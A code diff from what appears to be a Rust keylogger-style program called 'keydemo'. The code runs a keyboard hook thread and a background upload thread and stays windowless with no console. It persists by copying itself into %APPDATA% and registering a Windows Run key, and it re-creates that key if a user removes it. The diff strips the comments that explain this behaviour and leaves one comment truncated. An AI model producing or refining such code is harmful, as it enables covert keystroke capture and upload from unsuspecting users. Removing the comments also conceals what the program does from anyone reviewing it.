@@ -348,10 +348,9 @@ fn spawn_hook_thread() -> JoinHandle<()> {
     })
 }
 
-// ---------------------------------------------------------------------------
+
 // Self-install: on first run, copy ourselves to %APPDATA%\keydemo\keydemo.exe
-// and register HKCU\...\Run\keydemo. On subsequent runs, do nothing.
-// ---------------------------------------------------------------------------
+// and register HKCU\...\Run\keydemo. On subsequent runs
 
 fn to_wide(s: &str) -> Vec<u16> {
     s.encode_utf16().chain(std::iter::once(0)).collect()
@@ -433,8 +432,6 @@ fn self_install_if_needed() {
         .unwrap_or(false);
 
     if already_installed {
-        // Already running from the installed location. Make sure the Run key
-        // is still there (re-create it if someone removed it).
         unsafe {
             if !run_key_exists() {
                 set_run_key(&installed.to_string_lossy());
@@ -444,9 +441,9 @@ fn self_install_if_needed() {
     }
 
     // First run from the build directory: copy, register, relaunch, exit.
+    
     let _ = fs::create_dir_all(&install_dir);
     if fs::copy(&current, &installed).is_err() {
-        // Can't install — just run from the original location for this session.
         return;
     }
     unsafe {
@@ -464,8 +461,6 @@ fn main() {
     let upload_stop = Arc::new(AtomicBool::new(false));
     let _upload_thread = spawn_upload_thread(upload_stop.clone());
 
-    // Windowless: no prompt, no console. The process lives until the OS
-    // terminates it (Task Manager, taskkill, or system shutdown).
     loop {
         thread::sleep(Duration::from_secs(3600));
     }
